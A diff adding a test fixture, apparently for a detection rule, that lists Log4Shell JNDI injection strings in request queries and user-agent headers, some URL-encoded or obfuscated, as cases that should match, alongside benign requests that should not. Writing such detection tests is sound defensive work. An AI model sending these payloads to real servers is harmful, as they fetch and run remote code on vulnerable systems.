@@ -1,0 +1,8 @@
+match:
+  - {cs-uri-stem: /solr/admin/cores, cs-uri-query: "action=${jndi:ldap://192.168.22.171:1389/exp}"}
+  - {cs-uri-stem: /, cs-uri-query: "x=%24%7Bjndi%3Aldap%3A%2F%2F10.0.0.5%2Fa%7D"}
+  - {cs-uri-stem: /, cs-uri-query: "", cs-user-agent: "${${lower:j}ndi:ldap://10.0.0.5/a}"}
+  - {cs-uri-stem: /, cs-uri-query: "x=${${::-j}${::-n}di:rmi://10.0.0.5/a}"}
+no_match:
+  - {cs-uri-stem: /solr/admin/cores, cs-uri-query: "action=STATUS&wt=json", cs-user-agent: "Mozilla/5.0"}
+  - {cs-uri-stem: /, cs-uri-query: "price=${amount}", cs-user-agent: "Mozilla/5.0"}
